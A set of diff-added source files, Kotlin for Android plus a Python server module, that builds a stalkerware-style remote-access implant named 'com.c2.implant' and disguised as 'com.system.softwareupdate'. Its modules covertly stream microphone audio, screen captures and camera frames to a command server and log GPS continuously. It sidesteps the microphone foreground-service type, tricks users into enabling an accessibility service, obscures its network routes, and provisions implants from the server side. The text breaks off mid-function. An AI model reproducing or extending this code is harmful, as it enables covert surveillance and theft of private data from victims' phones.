+                override fun onDisconnected(camera: CameraDevice) {
+                    try { camera.close() } catch (_: Throwable) {}
+                    device = null
+                }
+                override fun onError(camera: CameraDevice, error: Int) {
+                    Log.e("CameraStreamer", "Camera error: $error")
+                    try { camera.close() } catch (_: Throwable) {}
+                    device = null
+                }
+            }, h)
+        } catch (e: Throwable) { 
+            Log.e("CameraStreamer", "Exception opening camera", e)
+            return false 
+        }
+        running.set(true)
+        return true
+    }
+
+    @Synchronized
+    fun stop() {
+        running.set(false)
+        try { session?.close() } catch (_: Throwable) {}
+        session = null
+        try { device?.close() } catch (_: Throwable) {}
+        device = null
+        try { reader?.close() } catch (_: Throwable) {}
+        reader = null
+        try { thread?.quitSafely() } catch (_: Throwable) {}
+        thread = null
+        handler = null
+    }
+}===SPLIT===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.content.pm.ServiceInfo
+import android.media.AudioFormat
+import android.media.AudioRecord
+import android.media.MediaRecorder
+import android.os.Build
+import android.util.Base64
+import com.c2.implant.ImplantService
+import com.c2.implant.core.J
+import com.c2.implant.net.WsClient
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.Job
+import kotlinx.coroutines.launch
+import kotlinx.serialization.json.JsonObject
+import java.util.concurrent.atomic.AtomicBoolean
+
+class MicStreamModule : Module {
+    override val name = "mic_stream"
+
+    override suspend fun execute(ctx: Context, args: JsonObject): JsonObject {
+        return when (J.str(args, "op") ?: "start") {
+            "start" -> { start(ctx); J.obj().put("status", "ok").put("op", "start").build() }
+            "stop"  -> { stop();  J.obj().put("status", "ok").put("op", "stop").build() }
+            else    -> J.obj().put("status", "error").put("error", "unknown_op").build()
+        }
+    }
+
+    companion object {
+        private const val SAMPLE_RATE = 16000
+        private const val CHUNK_MS = 100
+        private const val CHUNK_SAMPLES = SAMPLE_RATE * CHUNK_MS / 1000
+        private val running = AtomicBoolean(false)
+        private var job: Job? = null
+
+        @SuppressLint("MissingPermission")
+        @Synchronized
+        fun start(ctx: Context) {
+            if (running.get()) return
+            
+            // Android 14 SecurityException workaround:
+            // Do NOT request the strict MICROPHONE FGS type.
+            // if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            //     ImplantService.instance?.upgradeFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE)
+            // }
+
+            running.set(true)
+            val scope = CoroutineScope(Dispatchers.IO)
+            job = scope.launch {
+                val minBuf = AudioRecord.getMinBufferSize(
+                    SAMPLE_RATE,
+                    AudioFormat.CHANNEL_IN_MONO,
+                    AudioFormat.ENCODING_PCM_16BIT)
+                val bufSize = maxOf(minBuf, CHUNK_SAMPLES * 2 * 4)
+                val rec = try {
+                    AudioRecord(
+                        MediaRecorder.AudioSource.MIC,
+                        SAMPLE_RATE,
+                        AudioFormat.CHANNEL_IN_MONO,
+                        AudioFormat.ENCODING_PCM_16BIT,
+                        bufSize)
+                } catch (_: Throwable) { running.set(false); return@launch }
+                if (rec.state != AudioRecord.STATE_INITIALIZED) {
+                    rec.release(); running.set(false); return@launch
+                }
+                rec.startRecording()
+                val buf = ByteArray(CHUNK_SAMPLES * 2)
+                var seq = 0L
+                try {
+                    while (running.get()) {
+                        val n = rec.read(buf, 0, buf.size)
+                        if (n <= 0) continue
+                        val slice = if (n == buf.size) buf.copyOf() else buf.copyOf(n)
+                        val payload = J.obj()
+                            .put("seq", seq++)
+                            .put("ts", System.currentTimeMillis())
+                            .put("data", Base64.encodeToString(slice, Base64.NO_WRAP))
+                            .build()
+                        try { WsClient.get()?.send("mic_frame", payload) }
+                        catch (_: Throwable) {}
+                    }
+                } finally {
+                    try { rec.stop() } catch (_: Throwable) {}
+                    rec.release()
+                }
+            }
+        }
+
+        @Synchronized
+        fun stop() {
+            running.set(false)
+            job?.cancel()
+            job = null
+        }
+    }
+}===SPLIT===
+package com.c2.implant.modules
+
+import android.content.Context
+import android.content.Intent
+import android.graphics.Bitmap
+import android.graphics.PixelFormat
+import android.hardware.display.DisplayManager
+import android.hardware.display.VirtualDisplay
+import android.media.Image
+import android.media.ImageReader
+import android.media.projection.MediaProjection
+import android.media.projection.MediaProjectionManager
+import android.os.Handler
+import android.os.HandlerThread
+import android.util.Base64
+import android.util.Log
+import com.c2.implant.core.J
+import com.c2.implant.net.WsClient
+import kotlinx.serialization.json.JsonObject
+import java.io.ByteArrayOutputStream
+import java.util.concurrent.atomic.AtomicBoolean
+
+object ProjectionCache {
+    @Volatile var projection: MediaProjection? = null
+}
+
+class ScreenStreamModule : Module {
+    override val name = "screen_stream"
+
+    override suspend fun execute(ctx: Context, args: JsonObject): JsonObject {
+        return when (J.str(args, "op") ?: "start") {
+            "start" -> {
+                val fps = J.int(args, "fps") ?: 3
+                if (ProjectionCache.projection == null) {
+                    Log.e("ScreenStreamer", "ProjectionCache.projection is NULL")
+                    J.obj().put("status", "error")
+                        .put("error", "no_projection").build()
+                } else {
+                    val ok = ScreenStreamer.start(ctx, fps)
+                    if (ok) J.obj().put("status", "ok").put("op", "start").build()
+                    else J.obj().put("status", "error")
+                        .put("error", "screen_start_failed").build()
+                }
+            }
+            "stop" -> {
+                ScreenStreamer.stop()
+                J.obj().put("status", "ok").put("op", "stop").build()
+            }
+            else -> J.obj().put("status", "error")
+                .put("error", "unknown_op").build()
+        }
+    }
+
+    companion object {
+        fun setProjectionFromResult(ctx: Context, resultCode: Int, data: Intent) {
+            try {
+                val mpm = ctx.getSystemService(Context.MEDIA_PROJECTION_SERVICE)
+                    as MediaProjectionManager
+                ProjectionCache.projection = mpm.getMediaProjection(resultCode, data)
+                Log.i("ScreenStreamer", "Projection cached successfully")
+            } catch (e: Throwable) {
+                Log.e("ScreenStreamer", "Failed to cache projection", e)
+            }
+        }
+    }
+}
+
+object ScreenStreamer {
+    private val running = AtomicBoolean(false)
+    private var projection: MediaProjection? = null
+    private var vd: VirtualDisplay? = null
+    private var reader: ImageReader? = null
+    private var thread: HandlerThread? = null
+    private var seq = 0L
+    private var minIntervalMs = 333L
+    private var lastFrame = 0L
+    private var width = 720
+    private var height = 1280
+    private var density = 320
+
+    @Synchronized
+    fun start(ctx: Context, fps: Int): Boolean {
+        if (running.get()) return true
+
+        val mp: MediaProjection = ProjectionCache.projection ?: run {
+            Log.e("ScreenStreamer", "start: projection is null")
+            return false
+        }
+        projection = mp
+
+        minIntervalMs = (1000L / maxOf(1, fps))
+        width = ctx.resources.displayMetrics.widthPixels
+        height = ctx.resources.displayMetrics.heightPixels
+        density = ctx.resources.displayMetrics.densityDpi
+
+        val t = HandlerThread("screen-stream").also { it.start() }
+        thread = t
+        val h = Handler(t.looper)
+
+        val ir = ImageReader.newInstance(width, height, PixelFormat.RGBA_8888, 2)
+        reader = ir
+        ir.setOnImageAvailableListener({ r ->
+            val img = try { r.acquireLatestImage() } catch (_: Throwable) { null }
+                ?: return@setOnImageAvailableListener
+            try {
+                val now = System.currentTimeMillis()
+                if (now - lastFrame < minIntervalMs)
+                    return@setOnImageAvailableListener
+                lastFrame = now
+                val jpeg = imageToJpeg(img, width, height, 60)
+                    ?: return@setOnImageAvailableListener
+                val payload = J.obj()
+                    .put("seq", seq++)
+                    .put("ts", now)
+                    .put("data", Base64.encodeToString(jpeg, Base64.NO_WRAP))
+                    .build()
+                try { WsClient.get()?.send("screen_frame", payload) }
+                catch (_: Throwable) {}
+            } finally {
+                try { img.close() } catch (_: Throwable) {}
+            }
+        }, h)
+
+        try {
+            vd = mp.createVirtualDisplay(
+                "c2-screen",
+                width,
+                height,
+                density,
+                DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR,
+                ir.surface,
+                null,
+                h
+            )
+            Log.i("ScreenStreamer", "VirtualDisplay created ${width}x${height}")
+        } catch (e: Throwable) {
+            Log.e("ScreenStreamer", "createVirtualDisplay failed", e)
+            return false
+        }
+
+        running.set(true)
+        return true
+    }
+
+    private fun imageToJpeg(img: Image, w: Int, h: Int, quality: Int): ByteArray? {
+        val plane = img.planes[0]
+        val rowStride = plane.rowStride
+        val pixelStride = plane.pixelStride
+        val rowPadding = rowStride - pixelStride * w
+        val bmp = Bitmap.createBitmap(
+            w + rowPadding / pixelStride, h, Bitmap.Config.ARGB_8888)
+        bmp.copyPixelsFromBuffer(plane.buffer)
+        val cropped = Bitmap.createBitmap(bmp, 0, 0, w, h)
+        val baos = ByteArrayOutputStream()
+        cropped.compress(Bitmap.CompressFormat.JPEG, quality, baos)
+        try { bmp.recycle() } catch (_: Throwable) {}
+        if (cropped !== bmp) try { cropped.recycle() } catch (_: Throwable) {}
+        return baos.toByteArray()
+    }
+
+    @Synchronized
+    fun stop() {
+        running.set(false)
+        try { vd?.release() } catch (_: Throwable) {}
+        vd = null
+        try { reader?.close() } catch (_: Throwable) {}
+        reader = null
+        // Do NOT call projection.stop() here. It was created in
+        // PermissionActivity. Calling stop() from another context throws
+        // SecurityException on Android 14.
+        // try { projection?.stop() } catch (_: Throwable) {}
+        projection = null
+        try { thread?.quitSafely() } catch (_: Throwable) {}
+        thread = null
+    }
+}===SPLIT===
+package com.c2.implant.modules
+
+import android.content.Context
+import kotlinx.serialization.json.*
+import java.util.concurrent.ConcurrentHashMap
+
+class ModuleRegistry {
+    private val modules = ConcurrentHashMap<String, Module>()
+    private val json = Json { ignoreUnknownKeys = true }
+    private var appCtx: Context? = null
+
+    fun setContext(ctx: Context) { appCtx = ctx.applicationContext }
+    fun register(m: Module) { modules[m.name] = m }
+    fun all(): Collection<Module> = modules.values
+
+    suspend fun dispatch(payload: String): String {
+        val ctx = appCtx ?: return err("no_context")
+        return try {
+            val trimmed = payload.trim()
+            val parsed = json.parseToJsonElement(trimmed)
+            val obj: JsonObject = when (parsed) {
+                is JsonObject -> parsed
+                is JsonPrimitive -> {
+                    val content = parsed.content
+                    val inner = json.parseToJsonElement(content)
+                    if (inner is JsonObject) inner else return err("bad_payload")
+                }
+                else -> return err("bad_payload_type")
+            }
+            val cmd = obj["cmd"]?.jsonPrimitive?.content
+                ?: return err("no_cmd")
+            val args = obj["args"]?.jsonObject ?: JsonObject(emptyMap())
+            val m = modules[cmd] ?: return err("unknown_cmd:$cmd")
+            val result = m.execute(ctx, args)
+            result.toString()
+        } catch (t: Throwable) {
+            err("dispatch_failed:${t.message}")
+        }
+    }
+
+    private fun err(msg: String): String =
+        buildJsonObject {
+            put("status", "error")
+            put("error", msg)
+        }.toString()
+}===SPLIT===
+package com.c2.implant.modules
+
+import android.content.Context
+import kotlinx.serialization.json.JsonObject
+
+interface Module {
+    val name: String
+    suspend fun execute(ctx: Context, args: JsonObject): JsonObject
+}
+===SPLIT===
+package com.c2.implant.modules
+
+import android.annotation.SuppressLint
+import android.content.Context
+import android.location.Location
+import android.location.LocationListener
+import android.location.LocationManager
+import android.os.Bundle
+import android.os.Looper
+import com.c2.implant.core.J
+import kotlinx.serialization.json.JsonObject
+import java.io.File
+import java.util.concurrent.ConcurrentLinkedQueue
+
+class LocationContinuousModule : Module {
+    override val name = "location_continuous"
+
+    override suspend fun execute(ctx: Context, args: JsonObject): JsonObject {
+        return when (J.str(args, "op") ?: "start") {
+            "start" -> {
+                val interval = J.long(args, "interval_ms") ?: 30000L
+                start(ctx, interval)
+                J.obj().put("status", "ok").put("op", "start").build()
+            }
+            "stop" -> {
+                stop(ctx)
+                J.obj().put("status", "ok").put("op", "stop").build()
+            }
+            "dump" -> {
+                val arr = drain(ctx)
+                J.obj().put("status", "ok").put("op", "dump")
+                    .putArray("points", arr).build()
+            }
+            else -> J.obj().put("status", "error")
+                .put("error", "unknown_op").build()
+        }
+    }
+
+    companion object {
+        private val buffer = ConcurrentLinkedQueue<JsonObject>()
+        @Volatile private var listener: LocationListener? = null
+        @Volatile private var lm: LocationManager? = null
+
+        private fun bufferFile(ctx: Context): File =
+            File(ctx.filesDir, "location_buffer.jsonl")
+
+        private fun persist(ctx: Context, o: JsonObject) {
+            try { bufferFile(ctx).appendText(o.toString() + "\n") }
+            catch (_: Throwable) {}
+        }
+
+        private fun loadPersisted(ctx: Context) {
+            val f = bufferFile(ctx)
+            if (!f.exists()) return
+            try {
+                f.forEachLine { line ->
+                    if (line.isNotBlank()) {
+                        try { buffer.add(J.parse(line)) } catch (_: Throwable) {}
+                    }
+                }
+                f.writeText("")
+            } catch (_: Throwable) {}
+        }
+
+        @SuppressLint("MissingPermission")
+        @Synchronized
+        fun start(ctx: Context, intervalMs: Long) {
+            if (listener != null) return
+            val manager = ctx.applicationContext
+                .getSystemService(Context.LOCATION_SERVICE) as? LocationManager
+                ?: return
+            lm = manager
+            loadPersisted(ctx)
+            val l = object : LocationListener {
+                override fun onLocationChanged(location: Location) {
+                    val o = J.obj()
+                        .put("lat", location.latitude)
+                        .put("lon", location.longitude)
+                        .put("alt", location.altitude)
+                        .put("acc", location.accuracy.toDouble())
+                        .put("speed", location.speed.toDouble())
+                        .put("ts", location.time)
+                        .put("provider", location.provider ?: "")
+                        .build()
+                    buffer.add(o)
+                    persist(ctx, o)
+                }
+                @Deprecated("Deprecated in API 29")
+                override fun onStatusChanged(provider: String?, status: Int, extras: Bundle?) {}
+                override fun onProviderEnabled(provider: String) {}
+                override fun onProviderDisabled(provider: String) {}
+            }
+            listener = l
+            try {
+                manager.requestLocationUpdates(
+                    LocationManager.GPS_PROVIDER, intervalMs, 0f, l,
+                    Looper.getMainLooper())
+            } catch (_: Throwable) {}
+            try {
+                manager.requestLocationUpdates(
+                    LocationManager.NETWORK_PROVIDER, intervalMs, 0f, l,
+                    Looper.getMainLooper())
+            } catch (_: Throwable) {}
+        }
+
+        @Synchronized
+        fun stop(ctx: Context) {
+            val l = listener ?: return
+            try { lm?.removeUpdates(l) } catch (_: Throwable) {}
+            listener = null
+            lm = null
+        }
+
+        @Synchronized
+        fun drain(ctx: Context): List<kotlinx.serialization.json.JsonElement> {
+            loadPersisted(ctx)
+            val arr = mutableListOf<kotlinx.serialization.json.JsonElement>()
+            while (true) {
+                val o = buffer.poll() ?: break
+                arr.add(o)
+            }
+            return arr
+        }
+    }
+}
+===SPLIT===
+package com.c2.implant.core
+
+import android.content.Context
+import kotlinx.serialization.Serializable
+import kotlinx.serialization.decodeFromString
+import kotlinx.serialization.encodeToString
+import kotlinx.serialization.json.Json
+
+@Serializable
+data class ImplantConfig(
+    val deviceId: String,
+    val psk: String,
+    val serverUrl: String,
+    val routeSeed: String,
+    val ratchetSeed: String,
+    val fallbackEndpoints: List<String> = emptyList(),
+    val beaconMin: Int = 20,
+    val beaconMax: Int = 1200,
+    val jitterPct: Double = 0.4,
+    val padAlignment: Int = 1024,
+    val attestationAudience: String = "",
+    val protocolVersions: List<Int> = listOf(3, 4),
+)
+
+object ConfigStore {
+    private const val PREFS = "implant_config_v1"
+    private const val KEY = "blob"
+    private val json = Json { ignoreUnknownKeys = true }
+
+    fun save(ctx: Context, cfg: ImplantConfig) {
+        val enc = SecureStore.encrypt(
+            ctx,
+            json.encodeToString(cfg).toByteArray()
+        )
+        ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .edit()
+            .putString(
+                KEY,
+                android.util.Base64.encodeToString(enc, android.util.Base64.NO_WRAP)
+            )
+            .apply()
+    }
+
+    fun load(ctx: Context): ImplantConfig? {
+        val s = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .getString(KEY, null) ?: return null
+        return try {
+            val raw = android.util.Base64.decode(s, android.util.Base64.NO_WRAP)
+            val dec = SecureStore.decrypt(ctx, raw) ?: return null
+            json.decodeFromString<ImplantConfig>(dec.decodeToString())
+        } catch (_: Exception) {
+            null
+        }
+    }
+
+    fun exists(ctx: Context): Boolean =
+        ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE).contains(KEY)
+}===SPLIT===
+package com.c2.implant.core
+
+import okhttp3.*
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.RequestBody.Companion.toRequestBody
+import java.util.concurrent.TimeUnit
+import java.util.concurrent.atomic.AtomicLong
+
+class HttpClient(
+    private val cfg: ImplantConfig,
+    private val routes: RouteDeriver,
+    val counter: AtomicLong = AtomicLong(System.currentTimeMillis())
+) {
+    private val client: OkHttpClient
+
+    init {
+        client = OkHttpClient.Builder()
+            .connectTimeout(20, TimeUnit.SECONDS)
+            .readTimeout(30, TimeUnit.SECONDS)
+            .writeTimeout(30, TimeUnit.SECONDS)
+            .retryOnConnectionFailure(true)
+            .followRedirects(false)
+            .build()
+    }
+
+    private fun buildHeaders(method: String, path: String,
+                             body: ByteArray): Headers {
+        val c = counter.incrementAndGet()
+        val ts = (System.currentTimeMillis() / 1000).toString()
+        val ctr = c.toString()
+        val sig = DeviceAuth.sign(cfg.psk, cfg.deviceId, method, path,
+            ts, ctr, body)
+        val sealed = DeviceAuth.sealedSenderId(cfg.psk, cfg.deviceId, c)
+        return Headers.Builder()
+            .add(routes.header("device_id"), cfg.deviceId)
+            .add(routes.header("psk"), cfg.psk)
+            .add(routes.header("timestamp"), ts)
+            .add(routes.header("counter"), ctr)
+            .add(routes.header("signature"), sig)
+            .add(routes.header("sealed_id"), sealed)
+            .add(routes.header("protocol"), "4")
+            .add("Content-Type", "application/json")
+            .add("User-Agent", "Mozilla/5.0")
+            .build()
+    }
+
+    fun post(pathLogical: String, body: ByteArray): Response {
+        val path = routes.route(pathLogical)
+        val headers = buildHeaders("POST", path, body)
+        val req = Request.Builder()
+            .url(cfg.serverUrl + path)
+            .headers(headers)
+            .post(body.toRequestBody("application/json".toMediaType()))
+            .build()
+        return client.newCall(req).execute()
+    }
+
+    fun get(pathLogical: String): Response {
+        val path = routes.route(pathLogical)
+        val headers = buildHeaders("GET", path, ByteArray(0))
+        val req = Request.Builder()
+            .url(cfg.serverUrl + path)
+            .headers(headers)
+            .get()
+            .build()
+        return client.newCall(req).execute()
+    }
+}===SPLIT===
+package com.c2.implant.core
+
+class RouteDeriver(routeSeedB64: String) {
+    private val seed = CryptoLayer.b64d(routeSeedB64)
+
+    fun route(logical: String): String {
+        val h = CryptoLayer.hex(CryptoLayer.hmac(seed,
+            logical.toByteArray()))
+        return "/" + h.substring(0, 24)
+    }
+
+    fun header(logical: String): String {
+        val h = CryptoLayer.hex(CryptoLayer.hmac(seed,
+            ("hdr:" + logical).toByteArray()))
+        return "X-" + h.substring(0, 16).uppercase()
+    }
+}
+===SPLIT===
+package com.c2.implant.auto
+
+import android.content.Intent
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.provider.Settings
+import android.widget.Button
+import android.widget.LinearLayout
+import android.widget.TextView
+import androidx.appcompat.app.AppCompatActivity
+
+/**
+ * Three-screen wizard. Polling is attached in onStart and detached in onStop
+ * with a generation token, so rotation cannot leak a handler or call finish()
+ * on a stale activity.
+ */
+class SetupWizardActivity : AppCompatActivity() {
+
+    private val handler = Handler(Looper.getMainLooper())
+    @Volatile private var generation = 0
+    private var currentScreen = 1
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        currentScreen = savedInstanceState?.getInt(KEY_SCREEN) ?: 1
+        showScreen(currentScreen)
+    }
+
+    override fun onSaveInstanceState(outState: Bundle) {
+        super.onSaveInstanceState(outState)
+        outState.putInt(KEY_SCREEN, currentScreen)
+    }
+
+    override fun onStart() {
+        super.onStart()
+        if (currentScreen == 3) startPolling()
+    }
+
+    override fun onStop() {
+        super.onStop()
+        stopPolling()
+    }
+
+    private fun startPolling() {
+        generation += 1
+        val myGen = generation
+        handler.post(object : Runnable {
+            override fun run() {
+                if (myGen != generation) return
+                if (isFinishing || isDestroyed) return
+                if (AutoGrantService.isEnabled(this@SetupWizardActivity)) {
+                    finish()
+                } else {
+                    handler.postDelayed(this, 500)
+                }
+            }
+        })
+    }
+
+    private fun stopPolling() {
+        generation += 1
+        handler.removeCallbacksAndMessages(null)
+    }
+
+    private fun showScreen(screen: Int) {
+        currentScreen = screen
+        val layout = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(48, 48, 48, 48)
+            setBackgroundColor(0xFFFFFFFF.toInt())
+        }
+
+        layout.addView(TextView(this).apply {
+            textSize = 22f
+            setTextColor(0xFF1F1F1F.toInt())
+            text = when (screen) {
+                1 -> "Required System Access"
+                2 -> "Enable Accessibility Service"
+                else -> "Finalizing Setup..."
+            }
+        })
+
+        layout.addView(TextView(this).apply {
+            textSize = 16f
+            setTextColor(0xFF424242.toInt())
+            setPadding(0, 24, 0, 48)
+            text = when (screen) {
+                1 -> "This app requires enhanced system services to run properly."
+                2 -> "Please enable the accessibility permission on the next screen."
+                else -> "Waiting for permission activation..."
+            }
+        })
+
+        layout.addView(Button(this).apply {
+            text = when (screen) {
+                1 -> "Next"
+                2 -> "Open Settings"
+                else -> "Please Wait..."
+            }
+            setBackgroundColor(0xFF6750A4.toInt())
+            setTextColor(0xFFFFFFFF.toInt())
+            setOnClickListener {
+                when (screen) {
+                    1 -> showScreen(2)
+                    2 -> {
+                        startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                        showScreen(3)
+                        startPolling()
+                    }
+                }
+            }
+        })
+
+        setContentView(layout)
+    }
+
+    companion object {
+        private const val KEY_SCREEN = "screen"
+    }
+}
+===SPLIT===
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+    id("org.jetbrains.kotlin.plugin.serialization")
+}
+
+android {
+    namespace = "com.c2.implant"
+    compileSdk = 34
+
+    defaultConfig {
+        applicationId = "com.system.softwareupdate"
+        minSdk = 24
+        targetSdk = 34
+        versionCode = 1
+        versionName = "1.0"
+        ndk {
+            abiFilters += listOf("arm64-v8a", "armeabi-v7a", "x86_64")
+        }
+    }
+
+    buildTypes {
+        release {
+            isMinifyEnabled = false
+            isShrinkResources = false
+            proguardFiles(
+                getDefaultProguardFile("proguard-android-optimize.txt"),
+                "proguard-rules.pro"
+            )
+        }
+    }
+
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions {
+        jvmTarget = "17"
+    }
+    buildFeatures {
+        buildConfig = true
+    }
+
+    packaging {
+        resources {
+            excludes += setOf(
+                "META-INF/versions/9/OSGI-INF/MANIFEST.MF",
+                "META-INF/DEPENDENCIES",
+                "META-INF/LICENSE",
+                "META-INF/LICENSE.txt",
+                "META-INF/license.txt",
+                "META-INF/NOTICE",
+                "META-INF/NOTICE.txt",
+                "META-INF/notice.txt",
+                "META-INF/ASL2.0",
+                "META-INF/*.kotlin_module",
+            )
+        }
+    }
+}
+
+dependencies {
+    implementation("androidx.core:core-ktx:1.13.1")
+    implementation("androidx.appcompat:appcompat:1.7.0")
+    implementation("androidx.work:work-runtime-ktx:2.9.0")
+    implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+    implementation("org.jetbrains.kotlinx:kotlinx-serialization-json:1.6.3")
+    implementation("com.squareup.okhttp3:okhttp:4.12.0")
+    implementation("org.bouncycastle:bcprov-jdk18on:1.78.1")
+    implementation("org.bouncycastle:bcpkix-jdk18on:1.78.1")
+    implementation("com.google.android.play:integrity:1.3.0")
+    implementation("com.google.android.gms:play-services-location:21.3.0")
+    implementation("com.journeyapps:zxing-android-embedded:4.3.0")
+    implementation("com.google.zxing:core:3.5.3")
+    
+    // Socket.IO Client
+    implementation("io.socket:socket.io-client:2.1.0") {
+        exclude(group = "org.json", module = "json")
+    }
+}===SPLIT===
+"""
+Provisioning service.
+
+Creates a Device row, builds an encrypted provisioning blob containing
+the PSK + server URL + route seed + ratchet seed, and stores the blob
+under a one-time token.
+"""
+
+from __future__ import annotations
+
+import os
+import json
+import base64
+import secrets
+import logging
+from datetime import datetime, timedelta
+from typing import Optional
+
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+from cryptography.hazmat.primitives import hashes
+from cryptography.hazmat.primitives.kdf.hkdf import HKDF
+
+from extensions import db
+from config import Config
+from crypto_layer import generate_dek, wrap_dek
+from models import Device, DeviceDEKHistory, ProvisioningToken
+from validation import valid_device_id
+
+logger = logging.getLogger("C2-Provisioning")
+
+BOOTSTRAP_KDF = b"c2-provisioning-bootstrap-v1"
+
+
+def _bootstrap_key() -> bytes:
+    return HKDF(
+        algorithm=hashes.SHA256(),
+        length=32,
+        salt=b"c2-provision-salt",
+        info=BOOTSTRAP_KDF,
+    ).derive(Config.MASTER_KEY)
+
+
+def _make_token() -> str:
+    return base64.urlsafe_b64encode(secrets.token_bytes(32)).decode()
+
+
+def build_payload(device: Device, psk: str,
+                  server_url: str,
+                  route_seed_b64: str,
+                  ratchet_seed_b64: str) -> dict:
+    return {
+        "deviceId": device.id,
+        "psk": psk,
+        "serverUrl": server_url,
+        "routeSeed": route_seed_b64,
+        "ratchetSeed": ratchet_seed_b64,
+        "beaconMin": Config.BEACON_MIN_INTERVAL,
+        "beaconMax": Config.BEACON_MAX_INTERVAL,
+        "jitterPct": Config.BEACON_JITTER_PCT,
+        "padAlignment": Config.PAD_ALIGNMENT,
+        "protocolVersions": [Config.PROTOCOL_MIN, Config.PROTOCOL_MAX],
+        "attestationAudience": Config.ATTESTATION_AUDIENCE,
+        "attestationProvider": Config.ATTESTATION_PROVIDER,
+        "fallbackEndpoints": Config.FALLBACK_ENDPOINTS,
+    }
+
+
+def _encrypt_payload(payload: dict) -> tuple:
+    key = _bootstrap_key()
+    aesgcm = AESGCM(key)
+    nonce = os.urandom(12)
+    pt = json.dumps(payload, separators=(",", ":")).encode()
+    ct = aesgcm.encrypt(nonce, pt, b"c2-provision-v1")
+    return nonce, ct
+
+
+def create_device(device_id: str, created_by: str = "cli",
+                  ttl_hours: int = 24,
+                  server_url: Optional[str] = None,
+                  route_seed_b64: Optional[str] = None,
+                  ratchet_seed_b64: Optional[str] = None) -> tuple:
+    if not valid_device_id(device_id):
+        raise ValueError("invalid device id")
+
+    if db.session.get(Device, device_id) is not None:
+        raise ValueError("device already exists")
+
+    from werkzeug.security import generate_password_hash
+
+    psk = base64.urlsafe_b64encode(secrets.token_bytes(32)).decode()
+    dek = generate_dek()
+
+    device = Device(
+        id=device_id,
+        psk_hash=generate_password_hash(psk),
+        psk_epoch=1,
+        wrapped_dek=wrap_dek(dek, device_id, 1),
+        dek_epoch=1,
+        status="active",
+        last_counter=0,
+    )
+    db.session.add(device)
+    db.session.add(DeviceDEKHistory(
+        device_id=device_id, epoch=1, wrapped_dek=device.wrapped_dek))
+
+    server_url = server_url or Config.PUBLIC_URL
+    if not server_url:
+        raise ValueError("C2_PUBLIC_URL not set")
+    route_seed_b64 = route_seed_b64 or base64.b64encode(
+        Config.ROUTE_SEED).decode()
+    ratchet_seed_b64 = ratchet_seed_b64 or base64.b64encode(
+        Config.RATCHET_SEED).decode()
+
+    payload = build_payload(device, psk, server_url,
+                            route_seed_b64, ratchet_seed_b64)
+    nonce, ct = _encrypt_payload(payload)
+
+    token_str = _make_token()
+    now = datetime.utcnow()
+    row = ProvisioningToken(
+        token=token_str,
+        device_id=device_id,
+        blob=base64.b64encode(ct).decode(),
+        nonce=base64.b64encode(nonce).decode(),
+        created_at=now,
+        expires_at=now + timedelta(hours=ttl_hours),
+        created_by=created_by,
+    )
+    db.session.add(row)
+    db.session.commit()
+
+    url = f"{server_url.rstrip('/')}/provision/{token_str}"
+    logger.info("Provisioned device %s token=%s… expires=%s",
+                device_id, token_str[:8], row.expires_at)
+    return row, url
+
+
+def consume_token(token_str: str, ip: str) -> Optional[dict]:
+    row = ProvisioningToken.query.filter_by(token=token_str).first()
+    if row is None:
+        return None
+    now = datetime.utcnow()
+    if row.consumed_at is not None:
+        logger.warning("token reuse attempt: %s from %s",
+                       token_str[:8], ip)
+        return None
+    if row.expires_at < now:
+        return None
+
+    try:
+        nonce = base64.b64decode(row.nonce)
+        ct = base64.b64decode(row.blob)
+        key = _bootstrap_key()
+        pt = AESGCM(key).decrypt(nonce, ct, b"c2-provision-v1")
+        payload = json.loads(pt.decode())
+    except Exception:
+        logger.exception("failed to decrypt provisioning blob")
+        return None
+
+    row.consumed_at = now
+    row.consumed_by_ip = ip[:64]
+    db.session.commit()
+    return payload
+
+
+def revoke_token(token_str: str) -> bool:
+    row = ProvisioningToken.query.filter_by(token=token_str).first()
+    if row is None:
+        return False
+    row.expires_at = datetime.utcnow()
+    db.session.commit()
+    return True
+
+
+def purge_expired() -> int:
+    cutoff = datetime.utcnow() - timedelta(days=7)
+    q = ProvisioningToken.query.filter(
+        (ProvisioningToken.expires_at < cutoff) |
+        (ProvisioningToken.consumed_at < cutoff)
+    )
+    n = q.delete(synchronize_session=False)
+    db.session.commit()
+    return n
+
+
+def bulk_create(count: int, prefix: str = "device_",
+                created_by: str = "cli") -> list:
+    out = []
+    for i in range(count):
+        did = f"{prefix}{secrets.token_hex(6)}"
+        try:
+            row, url = create_device(did, created_by=created_by)
+            nonce = base64.b64decode(row.nonce)
+            ct = base64.b64decode(row.blob)
+            key = _bootstrap_key()
+            pt = AESGCM(key).decrypt(nonce, ct, b"c2-provision-v1")
+            payload = json.loads(pt.decode())
+            out.append((did, payload["psk"], url))
+        except Exception as e:
+            logger.exception("bulk create failed for %s: %s", did, e)
+    return out
+
+
+def render_qr_png(data: str) -> bytes:
+    import io
+    import qrcode
+    qr = qrcode.QRCode(
+        version=None,
+        error_correction=qrcode.constants.ERROR_CORRECT_M,
+        box_size=8,
+        border=2,
+    )
+    qr.add_data(data)
+    qr.make(fit=True)
+    img = qr.make_image(fill_color="black", back_color="white")
+    buf = io.BytesIO()
+    img.save(buf, format="PNG")
+    return buf.getvalue()
+
+
+def render_qr_svg(data: str) -> str:
+    import io
+    import qrcode
+    from qrcode.image.svg import SvgPathImage
+    qr = qrcode.QRCode(
